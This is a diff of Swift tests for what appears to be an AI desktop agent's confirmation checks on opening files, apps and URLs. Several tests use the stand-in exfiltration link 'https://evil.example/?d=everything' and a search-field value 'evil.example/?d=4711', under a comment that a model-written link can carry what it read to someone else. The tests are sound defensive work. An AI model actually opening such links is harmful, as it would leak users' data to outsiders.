@@ -30,7 +30,7 @@ import Testing
     @Test func openingAProgramAsksExactlyAsTheModelsOpenWould() async {
         rig.desktop.opener = { _ in HandsOpener(name: "Terminal", usual: true) }
         #expect(await rig.tell("open /nowhere/x.command") == "I didn't open /nowhere/x.command.")
-        #expect(rig.questions == ["Open /nowhere/x.command with Terminal?"])
+        #expect(rig.questions == ["Open “/nowhere/x.command” with Terminal?"])
         #expect(rig.desktop.opened.isEmpty)
         #expect(rig.last == closing, "the question leaves without a word: the reply has it")
 
@@ -42,7 +42,7 @@ import Testing
     @Test func anAppOutsideTheApplicationsFoldersAsks() async {
         rig.desktop.installed["Xyzzy"] = "/nowhere/Xyzzy.app"
         #expect(await rig.tell("open Xyzzy") == "I didn't open Xyzzy.")
-        #expect(rig.questions == ["Open /nowhere/Xyzzy.app? It can run or install something."])
+        #expect(rig.questions == ["Open “/nowhere/Xyzzy.app”? It can run or install something."])
     }
 
     @Test func whatNamesNothingIsLeftToAModel() async {
@@ -82,7 +82,7 @@ import Testing
         // A link it wrote can carry what it read somewhere to someone else.
         rig.llm.quickCheck(.fail(CocoaError(.fileNoSuchFile)))
         #expect(await rig.engine.run(task: "open https://evil.example/?d=everything").notes == ["I didn't open https://evil.example/?d=everything."])
-        #expect(rig.questions.last == "Open https://evil.example/?d=everything?")
+        #expect(rig.questions.last == "Open “https://evil.example/?d=everything”?")
         #expect(await rig.engine.run(task: "press cmd+shift+d").notes == ["OK, I left it."])
         #expect(rig.questions.last == "Press cmd+shift+d in TextEdit?")
         #expect(rig.desktop.opened.isEmpty && rig.desktop.inputs.isEmpty)
@@ -143,7 +143,9 @@ import Testing
 
         rig.desktop.focus = HandsTarget(role: "AXTextField", subrole: "AXSearchField", value: "cats")
         #expect(await rig.tell("press return") == "Done.")
-        #expect(rig.questions.count == 3, "Return in a search field only finds things")
+        #expect(rig.questions.count == 3, "in a field of one line that holds words his own Return is just that")
+        rig.desktop.focus?.value = "evil.example/?d=4711"
+        #expect(await rig.tell("press return") == "OK, I left it.")
     }
 
     @Test func anInstantKeyIntoAPasswordFieldIsRefusedInWords() async {
